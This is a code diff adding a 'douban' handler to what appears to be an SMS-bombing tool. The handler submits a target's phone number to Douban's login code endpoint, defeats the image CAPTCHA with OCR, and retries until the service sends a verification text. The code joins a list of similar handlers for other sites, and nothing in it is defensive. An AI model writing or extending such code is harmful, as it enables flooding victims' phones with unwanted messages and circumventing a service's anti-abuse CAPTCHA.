@@ -701,4 +701,115 @@ def draw(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw]
+def douban(tab, browser, phone, dry_run=True):
+    """168 豆瓣（accounts.douban.com）——手机号登录/注册发码，来自 GitHub
+    uernamezzj/SMS-Bombing「短信通道实收审计」plugins.py 的 douban handler（审计 REAL）。
+
+    2026-12-24 实测流程：
+      1) POST https://accounts.douban.com/j/mobile/login/request_phone_code
+         form: area_code=+86 & number=<手机号> & analytics=analytics_log
+         -> {"status":"failed","message":"captcha_required",
+             "payload":{"captcha_id":"phone:captcha:<hex>",
+                        "captcha_image_url":"https://accounts.douban.com/j/captcha/show?vid=...&size=small"}}
+      2) GET captcha_image_url（带会话 cookie，Referer accounts.douban.com）→ 6 位字符图 → ddddocr ≥
+      3) 再 POST 同一接口，加 captcha_id + captcha_solution → {"status":"success","message":"success"}
+         识别错 -> "图形验证码输入错误" + 新 captcha_id，换图重打（实测第 3 次成功）
+
+    成功判定：status == 'success'。无第三方滑块，只有普通字符图形码（OCR 可过）。
+    """
+    try:
+        import json as _json
+        import re
+        import requests
+    except Exception as e:
+        logger.info(f'douban失败：缺少 requests（{e}）')
+        return None
+    try:
+        from site10 import _ocr_img
+    except Exception as e:
+        logger.info(f'douban失败：无法导入 OCR（{e}）')
+        return None
+
+    UA = ('Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
+          '(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36')
+    API = 'https://accounts.douban.com/j/mobile/login/request_phone_code'
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({
+        'User-Agent': UA,
+        'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8',
+        'Referer': 'https://accounts.douban.com/passport/login',
+        'Origin': 'https://accounts.douban.com',
+        'X-Requested-With': 'XMLHttpRequest',
+    })
+
+    def base():
+        return {'area_code': '+86', 'number': phone, 'analytics': 'analytics_log'}
+
+    def fetch_captcha():
+        try:
+            r = s.post(API, data=base(), timeout=15)
+            d = r.json()
+        except Exception as e:
+            logger.info(f'douban取图码异常：{e}')
+            return None, None
+        if d.get('status') == 'success':
+            return {'already': True}, r.text
+        p = d.get('payload') or {}
+        if not (p.get('captcha_id') and p.get('captcha_image_url')):
+            logger.info(f'douban取图码失败：{r.text[:160]}')
+            return None, None
+        try:
+            img = s.get(p['captcha_image_url'],
+                        headers={'Referer': 'https://accounts.douban.com/'}, timeout=15).content
+            ans = re.sub(r'[^0-9A-Za-z]', '', _ocr_img(img))
+        except Exception as e:
+            logger.info(f'douban取图/OCR 异常：{e}')
+            return None, None
+        logger.info(f'douban 图形码 OCR：{ans!r}（len={len(ans)}）')
+        return {'id': p['captcha_id'], 'ans': ans}, r.text
+
+    cap, _ = fetch_captcha()
+    if not cap:
+        return None
+    if dry_run:
+        logger.info('douban dry-run 通过（取到图形码并可 OCR）')
+        return None
+    if cap.get('already'):
+        logger.info('douban 无需图形码直接成功')
+        return '{"status":"success"}'
+
+    for i in range(1, 9):
+        if not cap.get('ans'):
+            logger.info(f'douban 第{i}轮 OCR 为空，换图')
+            cap, _ = fetch_captcha()
+            if cap and cap.get('already'):
+                return '{"status":"success"}'
+            continue
+        data = base()
+        data['captcha_id'] = cap['id']
+        data['captcha_solution'] = cap['ans']
+        try:
+            r = s.post(API, data=data, timeout=15)
+            body = r.text
+            d = r.json()
+        except Exception as e:
+            logger.info(f'douban提交异常：{e}')
+            return None
+        logger.info(f'----douban{mask_phone(phone)}----：{body[:200]}')
+        if d.get('status') == 'success':
+            return body
+        msg = str(d.get('message', '')) + str(d.get('description', ''))
+        if 'captcha' in msg or '验证码' in msg:
+            cap, _ = fetch_captcha()
+            if cap and cap.get('already'):
+                return '{"status":"success"}'
+            continue
+        logger.info(f'douban失败：{msg[:100]}')
+        return None
+    logger.info('douban失败：图形码 8 次未过')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban]
